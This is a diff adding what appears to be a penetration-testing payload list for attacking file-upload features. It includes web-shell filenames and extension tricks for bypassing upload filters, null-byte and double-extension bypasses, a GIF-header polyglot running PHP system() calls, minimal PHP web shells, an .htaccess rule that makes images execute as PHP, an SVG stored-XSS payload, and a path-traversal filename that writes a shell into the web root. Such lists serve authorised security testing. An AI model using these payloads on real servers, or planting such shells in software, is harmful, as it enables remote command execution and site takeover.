@@ -1,0 +1,35 @@
+# Malicious File Upload — get a shell or stored XSS past upload filters.
+# --- Web-shell extensions to try (when server executes them) ---
+shell.php
+shell.php5
+shell.phtml
+shell.pHp
+shell.php.jpg
+shell.jpg.php
+shell.asp
+shell.aspx
+shell.jsp
+shell.jspx
+# --- Double extension / null byte / trailing chars (filter bypass) ---
+shell.php%00.jpg
+shell.php;.jpg
+shell.php .jpg
+shell.php....
+shell.php/
+# --- Content-Type spoof (keep .php, lie about the type) ---
+# Content-Type: image/jpeg  on a .php body
+# --- Magic-byte prefix so content sniffers see an image ---
+# GIF header makes a polyglot that still runs as PHP:
+GIF89a;<?php system($_GET['c']); ?>
+# --- Minimal PHP web shell body ---
+<?php system($_REQUEST['cmd']); ?>
+<?=`$_GET[0]`?>
+# --- .htaccess trick: make the server run .jpg as PHP ---
+# .htaccess:  AddType application/x-httpd-php .jpg
+# --- SVG = stored XSS when served inline ---
+<svg xmlns="http://www.w3.org/2000/svg" onload="alert(document.domain)"/>
+# --- XXE via upload (DOCX/XLSX/SVG that the server parses) ---
+# embed an external entity in the XML part.
+# --- Path traversal in the filename (overwrite files) ---
+../../../../var/www/html/shell.php
+# --- Pixel-flood / zip-bomb for DoS (only in scope) ---
